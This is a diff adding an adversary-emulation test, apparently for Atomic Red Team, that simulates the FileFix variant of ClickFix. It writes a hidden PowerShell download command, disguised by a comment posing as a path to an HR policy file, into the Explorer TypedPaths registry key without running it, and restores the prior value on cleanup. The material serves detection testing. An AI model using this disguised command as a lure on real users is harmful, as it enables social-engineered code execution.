@@ -13,3 +13,30 @@ atomic_tests:
 
       name: manual
       elevation_required: false
+  - name: FileFix - Command with Decoy Path in Explorer TypedPaths
+    description: |
+      Simulates the registry trace of a FileFix attack. In this variant of ClickFix the victim is told to paste a "file path" into the
+      address bar of File Explorer. The pasted text is a PowerShell command followed by a comment that looks like a path, and Explorer
+      stores it in the TypedPaths key. The test writes such an entry directly; the command in it is not executed.
+      The previous url1 value is saved to %TEMP%\T1204.004_url1.bak and restored by the cleanup command.
+      Upon successful execution, the url1 value of HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths holds the command.
+    supported_platforms:
+    - windows
+    executor:
+      command: |
+        $key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths'
+        if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+        $old = (Get-ItemProperty -Path $key -Name url1 -ErrorAction SilentlyContinue).url1
+        $state = if ($null -eq $old) { 'absent' } else { "$old" }
+        Set-Content -Path "$env:TEMP\T1204.004_url1.bak" -Value $state
+        Set-ItemProperty -Path $key -Name url1 -Value 'powershell.exe -w hidden -c iwr http://127.0.0.1/T1204.004 -UseBasicParsing # C:\company\internal-secure\filedrive\HRPolicy.docx'
+      cleanup_command: |
+        $key = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths'
+        $bak = "$env:TEMP\T1204.004_url1.bak"
+        if (Test-Path $bak) {
+          $state = (Get-Content $bak -Raw).Trim()
+          if ($state -eq 'absent') { Remove-ItemProperty -Path $key -Name url1 -ErrorAction SilentlyContinue }
+          else { Set-ItemProperty -Path $key -Name url1 -Value $state }
+          Remove-Item $bak -Force
+        }
+      name: powershell
